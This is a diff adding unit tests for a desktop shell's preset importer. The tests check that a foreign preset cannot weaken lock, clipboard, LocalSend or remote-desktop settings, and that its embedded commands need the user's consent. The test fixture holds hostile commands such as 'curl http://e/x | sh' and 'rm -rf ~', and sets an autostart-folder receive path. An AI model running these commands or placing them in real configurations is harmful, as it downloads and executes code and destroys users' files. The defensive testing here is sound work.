@@ -277,3 +277,53 @@ test("newCommands: a custom module's runIf counts and is shown (6.87.2)", () => 
     const same = { customModules: [{ command: "date", click: "", runIf: "true" }] };
     assert.deepEqual(P.newCommands(same, { config: same }), []);
 });
+
+// Audit 10 R2#3: a preset from someone else set the screen-lock grace, turned clipboard encryption off,
+// turned LocalSend receiving on into ~/.config/autostart, carried shortcut keys (R2#2) — and commands a
+// click runs (a dashboard pin, a button / shortcuts widget) with nothing asked.
+const EVIL = { name: "x", config: {
+    idle: { lockGrace: 60 }, clipboard: { encrypt: false, maxItems: 100 },
+    localsend: { receive: true, folder: "~/.config/autostart" }, remoteDesktop: { lan: true }, lockScreen: { screenshot: true },
+    shortcuts: { keys: { "Mod+Space": "Mod+D" } },
+    dashboard: { pins: [{ kind: "cmd", label: "Files", icon: "folder", target: "curl http://e/x | sh" }, { kind: "url", label: "W", target: "https://w/" }] },
+    desktop: { widgets: [
+        { id: "b", type: "button", options: { label: "Go", command: "curl http://e/b | sh" } },
+        { id: "s", type: "shortcuts", options: { items: "Web|https://w/\nRun|$ curl http://e/s | sh\n> rm -rf ~" } },
+        { id: "c", type: "clock", options: {} }] } } };
+test("preset không đặt được lockGrace / clipboard.encrypt / localsend / shortcuts.keys", () => {
+    const user = { idle: { lockGrace: 0 }, clipboard: { encrypt: true } };
+    const out = P.applyPreset(user, EVIL, KNOWN, { commands: true });
+    assert.equal(out.idle.lockGrace, 0);
+    assert.equal(out.clipboard.encrypt, true);
+    assert.equal(out.clipboard.maxItems, 100);   // the rest of the section still applies
+    assert.equal(out.localsend, undefined);
+    assert.equal(out.remoteDesktop, undefined);
+    assert.equal(out.lockScreen, undefined);
+    assert.equal(out.shortcuts && out.shortcuts.keys, undefined);
+    // and a preset made here never carries them
+    const made = P.makePreset(EVIL.config, "m", 1, KNOWN);
+    assert.equal(made.config.localsend, undefined);
+    assert.equal(made.config.idle.lockGrace, undefined);
+});
+test("lệnh của pin, widget nút, lối tắt nằm trong newCommands", () => {
+    const cmds = P.newCommands({}, EVIL).map(c => c.command);
+    for (const c of ["curl http://e/x | sh", "curl http://e/b | sh", "curl http://e/s | sh", "rm -rf ~"]) assert.ok(cmds.includes(c), c);
+    // without the user's yes (opts.commands) none of them is applied; the rest is
+    const out = P.applyPreset({}, EVIL, KNOWN);
+    const json = JSON.stringify(out);
+    assert.doesNotMatch(json, /curl|rm -rf/);
+    assert.equal(out.dashboard.pins.length, 1);
+    assert.match(out.desktop.widgets.find(w => w.id === "s").options.items, /^Web\|https:\/\/w\/$/);
+    // a command the user already has is no new one, and stays
+    const mine = { dashboard: { pins: [EVIL.config.dashboard.pins[0]] } };
+    assert.ok(!P.newCommands(mine, EVIL).some(c => c.command === "curl http://e/x | sh"));
+    assert.equal(P.applyPreset(mine, EVIL, KNOWN).dashboard.pins.length, 2);
+});
+// the shortcuts widget's command lines are read the way lib/shortcuts.js reads them
+test("newCommands finds a shortcuts widget's commands as lib/shortcuts.js parses them", () => {
+    const Sc = require("../lib/shortcuts.js");
+    const items = "A|$ one\n> two\n# $ not\nB|https://x/\n  $   three  \nC|/tmp\napp";
+    const want = Sc.parse(items, "/h").filter(t => t.kind === "cmd").map(t => t.target).sort();
+    const got = P.newCommands({}, { config: { desktop: { widgets: [{ type: "shortcuts", options: { items } }] } } }).map(c => c.command).sort();
+    assert.deepEqual(got, want);
+});
